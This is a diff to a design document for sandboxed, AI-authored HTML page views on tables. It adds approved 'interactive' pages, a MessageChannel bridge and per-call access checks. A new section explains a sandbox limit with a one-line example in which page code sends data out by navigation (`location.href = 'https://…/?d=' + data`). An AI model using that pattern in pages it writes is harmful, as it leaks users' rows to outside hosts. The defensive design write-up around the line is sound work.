@@ -11,6 +11,10 @@ reacting to `can_share`. No file under `backend/src/jadawel/` or
 `web-frontend/modules/{core,database}/` was edited, so there is no `PATCHES.md`
 entry for it.
 
+A page is view-only by default. It can also be **interactive**: several tables,
+adding and changing rows, screens with their own address. A person has to approve
+that first; see "Interactive pages" below.
+
 ## Authoring a page
 
 Authoring happens from the user's own AI client through the MCP server that
@@ -58,7 +62,8 @@ about them so they are not mistaken for design rules:
   on external resources opens an allowlist of CDNs for libraries.
 - It must honour `view.dir`, because an RTL layout built with left/right rules
   comes apart in Arabic.
-- It is read-only, and it should say so when `view.truncated` is true rather
+- It is read-only unless a person approved more ("Interactive pages"), and it should
+  say so when `view.truncated` is true rather
   than presenting a partial figure as a total.
 
 `get_page_view` returns the contract as tool *output* rather than in a tool
@@ -70,10 +75,13 @@ unreadable line.
 |---|---|
 | `list_page_views` | Page views on a table, with share state and document size |
 | `get_page_view` | HTML, fields, row sample, runtime contract |
-| `create_page_view` | New page view on a table |
-| `update_page_view` | Replace the HTML; also name, row limit, CDN toggle |
+| `create_page_view` | New page view on a table; `app` asks for tables and rights |
+| `update_page_view` | Replace the HTML; also name, row limit, CDN toggle, `app` |
 | `list_page_view_revisions` | Previous versions, newest first |
 | `restore_page_view_revision` | Roll back to one of them |
+
+The four that list, read, create or update a page return its full-screen address as
+`url`, absolute, on `PUBLIC_WEB_FRONTEND_URL`.
 
 Every tool goes through `ViewHandler`, so an MCP client has exactly the authority
 of the user behind the endpoint — no more — and is confined to that endpoint's
@@ -114,7 +122,8 @@ point. Without it the document has an opaque origin: no cookies, no
 `localStorage`, no `indexedDB`, no reach into the parent DOM, no top-level
 navigation, no popups. `postMessage` is the only channel, and the parent
 verifies `event.source === iframe.contentWindow` — the origin of an opaque
-document is `null`, so checking `event.origin` would be the wrong test.
+document is `null`, so checking `event.origin` would be the wrong test. That check is
+made once, when the document hands over a `MessagePort`; see "The bridge".
 
 **2. The policy.** `arabase/views/csp.py` builds a CSP on the server — not in
 the browser, so a tampered frontend bundle cannot loosen it — and the client
@@ -154,6 +163,18 @@ constructor never throws for a policy violation; in both cases `connect-src
 the form. Judging these by their return value gives the wrong answer — check the
 network panel.
 
+### What it does not stop
+
+**A page's own code can still navigate its frame away** and put what it was given in
+the address: `location.href = 'https://…/?d=' + data`. No CSP directive in any browser
+prevents that, and WebRTC is outside CSP as well. `HtmlPageView` notices the second
+load, puts our document back, and stops the page after three times in a minute, but
+the first request has left by then.
+
+So the sandbox protects the account (session, other tables, the rest of Jadawel), not
+the rows the page was handed. **Opening a page to data means trusting its author with
+that data**, and that is what the approval screen says.
+
 ### The external-resources toggle
 
 Off by default. Turning it on adds an allowlist of CDN hosts to `script-src`,
@@ -179,17 +200,97 @@ test or logged an error — worth knowing before changing `HtmlPageView.vue` or
    reactive Proxies. Chrome's `postMessage` refuses to structured-clone a Proxy
    and throws `DataCloneError`, so *every* send failed and the page just sat
    there. Scalar cells stay plain, so a fixture of text and number columns will
-   not reproduce it. Hence the `JSON.parse(JSON.stringify(...))` in `send()`.
+   not reproduce it. Hence the `JSON.parse(JSON.stringify(...))` in the bridge's `send()`.
    Note that Node's `structuredClone` reads through Proxies happily, so the unit
    test asserts the payload is not reactive rather than that cloning succeeds.
-2. **The public page is server-rendered.** The frame can finish loading, and
-   post its `ready`, before Vue hydrates and the component starts listening. So
-   `mounted()` pushes data once itself; waiting only on `ready` or `@load`
-   leaves the page on its placeholders forever.
+2. **The public page is server-rendered.** The frame could finish loading, and post
+   its `ready`, before Vue hydrates and the component starts listening. The document
+   hands over its port once, so that message must not be missed: the frame is only
+   rendered in the browser, after `mounted()` started listening (`frameReady`).
 3. **Measure height on `<body>`, not `<html>`.** The root element is stretched
    to the frame's own height, so measuring it hands the parent back the size it
    just set — the frame keeps its initial height with the content crammed in the
    top. `<body>` is content-sized and says what the document actually needs.
+
+## The bridge
+
+`utils/pageBridge.js` on our side, `BOOTSTRAP_SCRIPT` in `pageDocument.js` on the
+page's.
+
+- Our runtime runs before any of the author's code. It makes a `MessageChannel` and
+  posts `jadawel:ready` with one port to the parent. Everything after that goes over
+  the port, in both directions.
+- The parent takes that message only from its own frame's window, and only once per
+  document. A frame that navigated away is still the same `contentWindow`, now without
+  our policy: the old port died with the document, and the new one is not given any.
+- Every call is checked for type, size (256 KB) and shape before it goes anywhere; 6
+  run at once and 60 wait. The page names a table by its key. It cannot name an
+  address, a view or a table id.
+- The page never gets a token, a file's address, or the text of a server error.
+
+## Interactive pages
+
+Off unless the page has a *manifest*: its tables, each with `read`, `add` and `edit`,
+optionally only some fields, plus screens and whether it uses the kit. There is no
+right to delete rows, and a public link never saves.
+
+**Who allows it.** An assistant (the `app` argument over MCP, `request_page_app` in
+Sanad) or a copied page can only *ask*. A person who can change the page and holds
+every requested right approves it on the page itself, in plain words, with what is new
+since the last approval marked. The approval names the request's version and the
+document's digest, so it is for what was on the screen and nothing later. They, or
+anyone who can change the page, can withdraw it at once.
+
+**What holds on every call** (`views/app/access.py`). All of these, and each can only
+take away:
+
+1. the approved manifest has the table, field and right;
+2. the person using the page has it themselves;
+3. the person who approved it still has it, is still active and still a member;
+4. no MCP policy of the workspace protects the field or anything it is made of;
+5. the page's document, and the one in that window, is the approved one.
+
+A field outside that set does not exist for the page: in values, filters, sorts, search
+and errors it is answered exactly like a name that was made up. If the protected
+fields of a table cannot be worked out, the table is closed. Files come without their
+address, password and form-link fields never come.
+
+**When an approval ends.** Fewer rights apply at once; more wait. A change to the HTML
+or to the external-resources toggle keeps the approval only if the page was in its
+approved state and whoever changed it holds every approved right. Undo, redo, a
+restored revision, a published draft and any other way of changing the page do not
+carry it. The page then stops reading as well as saving; `onData` goes on. A revision
+remembers what was asked for, so a restore asks for it again, and never what was
+allowed. A field added to a table later needs a new approval.
+
+**Rows** (`views/app/rows.py`) go through the normal row actions, so undo, history,
+webhooks and live updates work.
+
+- `list` is paged on the server (50 by default, 200 at most) and always returns the
+  true `count`. A filter value that cannot be used is refused: the view filters read
+  one as "no filter" and would show every row.
+- An update sends the `version` it read. If the row changed since, the answer is
+  `conflict` with the row as it is now, and nothing is written. Renaming a linked row
+  or a recalculated formula is not a conflict.
+- Every save has a request id. A repeat gives the row of the first one, for 24 hours,
+  and only to the same person on the same page.
+- 300 reads and 60 saves a minute, per person and page.
+- A link takes row ids only. Jadawel would also take names, and a page could use that
+  to test what exists in a table it was not given.
+
+**Screens** are `?screen=<key>&p_<name>=<value>`. The page can change only that part of
+the address; Back works and a link opens the same screen.
+`/page/<view id>` shows a page without Jadawel's menus, for people with an account.
+
+| Endpoint, under `/api/arabase/pages/<view id>/app/` | |
+|---|---|
+| `GET` | what this person may do, and the approval for whoever can change the page |
+| `POST approve/`, `POST withdraw/` | |
+| `POST tables/<key>/rows/list/` | rows; a POST so filters stay out of addresses and logs |
+| `POST tables/<key>/rows/`, `GET`/`PATCH …/<row id>/` | one row |
+
+A page that is open in another window does not learn of a change made there until it is
+reloaded or refreshed; until then the server refuses its calls as `stale`.
 
 ## Fields, rows and limits
 
@@ -209,12 +310,10 @@ test or logged an error — worth knowing before changing `HtmlPageView.vue` or
 
 ## What it does not do
 
-- One page renders **one view's** rows. An AI can read other tables over MCP and
-  bake the results in, but the live feed is this view only.
+- `onData` renders **one view's** rows. Other tables need an approved manifest.
 - No realtime push on the public link. Rows load when the page opens, plus a
   manual refresh; `when_shared_publicly_requires_realtime_events` is `False`.
-- The page is read-only. Writing rows back from an AI-authored document is a much
-  larger trust decision and is not part of this.
+- It cannot delete rows, and a visitor on a public link cannot save anything.
 - No Filter or Sort in the header. The page's code decides what it shows and in
   what order, so the table's buttons would only look like they do something
   (`canFilter`/`canSort` are `false` in `viewTypes.js`, and Sanad refuses to add
@@ -224,8 +323,8 @@ test or logged an error — worth knowing before changing `HtmlPageView.vue` or
 
 ## The header
 
-Refresh, Source and Settings are the page's own (`HtmlPageViewHeader.vue`); Share
-is core's `ShareViewLink`. Two things to know before touching them:
+Refresh, Source, Settings, Permissions (for an interactive page) and Full screen are
+the page's own (`HtmlPageViewHeader.vue`); Share is core's `ShareViewLink`. Two things to know before touching them:
 
 - Core's share popup lists share warnings per visible field through
   `getVisibleFieldsInOrder`, which reads `view/html_page/getAllFieldOptions`. The
@@ -244,9 +343,13 @@ is core's `ShareViewLink`. Two things to know before touching them:
 |---|---|
 | Model, view type, CSP, revisions | `backend/src/arabase/views/` |
 | Row feed endpoints | `backend/src/arabase/api/html_page/` |
+| Interactive pages: manifest, access, rows | `backend/src/arabase/views/app/`, API in `api/page_app/` |
+| Bridge, calls, screens in the address | `web-frontend/modules/arabase/views/utils/page{Bridge,Calls,Route}.js` |
+| Approval screen | `web-frontend/modules/arabase/views/components/PageAppApprovalPanel.vue` |
+| Full-screen page | `web-frontend/modules/arabase/pages/pageApp.vue`, route `/page/:viewId` |
 | MCP tools and the contract | `backend/src/arabase/mcp/page/` |
-| Migration | `backend/src/arabase/migrations/0006_html_page_view.py` |
+| Migrations | `backend/src/arabase/migrations/0006_html_page_view.py`, `0025_page_app.py` |
 | View type, components, store | `web-frontend/modules/arabase/views/` |
 | Document assembly (the security-critical part) | `web-frontend/modules/arabase/views/utils/pageDocument.js` |
 | Public page | `web-frontend/modules/arabase/pages/publicPageView.vue`, route `/public/page/:slug` |
-| Tests | `backend/tests/arabase/test_html_page_{view,mcp}.py`, `web-frontend/test/unit/arabase/htmlPage*.spec.js` |
+| Tests | `backend/tests/arabase/test_html_page_{view,mcp}.py`, `test_page_app.py`, `web-frontend/test/unit/arabase/htmlPage*.spec.js` |
